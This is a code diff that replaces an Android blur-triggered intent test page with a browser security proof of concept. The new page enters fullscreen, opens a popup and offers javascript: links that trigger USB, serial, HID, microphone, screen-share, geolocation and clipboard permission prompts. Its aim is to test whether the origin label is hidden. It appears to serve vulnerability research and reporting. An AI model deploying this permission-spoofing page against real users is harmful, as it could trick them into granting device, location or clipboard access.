@@ -1,19 +1,60 @@
 <!DOCTYPE html>
 <html>
 <head>
-<meta charset="utf-8">
-<title>ZC14: Blur Trigger</title>
+  <meta charset="UTF-8">
+  <title>Security PoC - Permission Origin Spoof</title>
+  <style>
+    body { font-family: 'Segoe UI', Tahoma, sans-serif; text-align: center; padding: 50px; background: #f8f9fa; }
+    .main-box { border: 2px dashed #1a73e8; padding: 30px; display: inline-block; border-radius: 15px; background: white; }
+    button { padding: 15px 30px; background: #1a73e8; color: white; border: none; border-radius: 8px; cursor: pointer; font-weight: bold; }
+    .note { color: #d93025; font-size: 14px; margin-top: 15px; }
+  </style>
 </head>
-<body style="font:12px monospace;background:#111;color:#ff0;padding:12px">
-ZC14: Intent fires on window blur (tab switch / notification pull)...
-<div id="s">Waiting for blur event (pull notification bar or switch tab)...</div>
+<body>
+
+<div class="main-box">
+  <h2>Chromium Permission Spoofing Research</h2>
+  <button onclick="launchExploit()">1. Enter Fullscreen & Open Popup</button>
+</div>
+
 <script>
-var fired=false;
-window.addEventListener('blur',function(){
-  if(fired)return;fired=true;
-  document.getElementById('s').textContent='Blur! Firing intent...';
-  location.href='intent://www.youtube.com/watch?v=dQw4w9WgXcQ#Intent;scheme=https;package=com.google.android.youtube;category=android.intent.category.BROWSABLE;end';
-});
+  function launchExploit() {
+    // Request Fullscreen to trigger the layout bug on Windows
+    document.documentElement.requestFullscreen().then(() => {
+      setTimeout(() => {
+        const newWindow = window.open("about:blank", "_blank", "width=500,height=600");
+        
+        // Defining the scripts
+        const usbCode = "javascript:navigator.usb.requestDevice({filters:[]});";
+        const serialCode = "javascript:navigator.serial.requestPort({filters:[]});";
+        const hidCode = "javascript:navigator.hid.requestDevice({filters:[]});";
+        const audioCode = "javascript:navigator.mediaDevices.getUserMedia({audio: true});";
+        const shareScrCode = "javascript:navigator.mediaDevices.getDisplayMedia();";
+        const geolocationCode = "javascript:navigator.geolocation.getCurrentPosition(p=>alert('Lat:'+p.coords.latitude));";
+        const clipboardReadCode = "javascript:navigator.clipboard.readText().then(t=>alert('Clipboard: '+t));";
+        const clipboardWriteCode = "javascript:navigator.clipboard.writeText('Spoofed!');";
+
+        // Injecting the exact list from the original report
+        newWindow.document.body.innerHTML = `
+          <div style="font-family:sans-serif; padding:20px;">
+            <h3 style="color:#1a73e8;">Testing Permission Origins</h3>
+            <hr>
+            <a href="${usbCode}">Wrong (USB)</a> <br><br>
+            <a href="${serialCode}">Wrong (Serial)</a><br><br>
+            <a href="${hidCode}">Wrong (HID)</a><br><br>
+            <a href="${audioCode}">Normal (Audio)</a><br><br>
+            <a href="${shareScrCode}">Normal (ShareScr)</a><br><br>
+            <a href="${geolocationCode}">Normal (GeoCode)</a><br><br>
+            <a href="${clipboardReadCode}">Normal (Clipboard Read)</a><br><br>
+            <a href="${clipboardWriteCode}">Click Me (Clipboard Write)</a><br><br>
+            <p style="font-size:12px; color:red;"><b>Check if the origin label at the top is cropped/hidden by the Bookmarks Bar.</b></p>
+          </div>
+        `;
+        newWindow.focus();
+      }, 800);
+    });
+  }
 </script>
+
 </body>
 </html>
